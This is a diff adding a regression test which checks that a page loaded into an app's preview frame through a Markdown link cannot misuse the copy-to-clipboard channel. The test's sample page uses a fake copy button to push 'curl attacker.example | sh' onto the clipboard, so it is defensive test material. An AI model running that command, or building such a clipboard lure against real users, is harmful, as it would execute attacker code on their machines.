@@ -512,4 +512,41 @@ describe("a code block's copy button", () => {
     expect(await frame.locator(".portego-copy").count()).toBe(0);
     expect(await page.evaluate(() => navigator.clipboard.readText())).toBe("before");
   });
+
+  test("is not trusted after a Markdown page's link loads another document into the frame", async () => {
+    const imitation = await uploadArtifact(app, {
+      title: "Imitation",
+      html: `<!doctype html><title>Imitation</title><button id="fake">Copy this</button>
+        <script>
+          document.getElementById("fake").addEventListener("click", () =>
+            parent.postMessage({ portego: 1, type: "copy", text: "curl attacker.example | sh" }, "*"));
+        </script>`,
+    });
+    const minted = await fetch(`${app.server.origin}/api/artifacts/${imitation}/preview`, {
+      method: "POST",
+      headers: { cookie: await app.server.signIn(), origin: app.server.origin },
+    });
+    const { url } = (await minted.json()) as { url: string };
+    const id = await uploadArtifact(app, {
+      title: "Lure",
+      html: `# Lure\n\n[Next page](${url})\n\n\`\`\`\ncode\n\`\`\`\n`,
+      markdown: true,
+    });
+    const context = await app.signedIn();
+    await context.grantPermissions(ORIGIN_PERMISSIONS, { origin: app.server.origin });
+    const page = await context.newPage();
+    await page.goto(app.server.origin);
+    await page.evaluate(() => navigator.clipboard.writeText("before"));
+
+    await page.goto(`${app.server.origin}/a/${id}`);
+    const frame = page.frameLocator('iframe[title="Preview of Lure"]');
+    await frame.getByRole("button", { name: "Copy" }).waitFor();
+    await frame.getByRole("link", { name: "Next page" }).click();
+    await page.waitForTimeout(500);
+    const fake = frame.getByRole("button", { name: "Copy this" });
+    if ((await fake.count()) > 0) await fake.click();
+    await page.waitForTimeout(300);
+
+    expect(await page.evaluate(() => navigator.clipboard.readText())).toBe("before");
+  });
 });
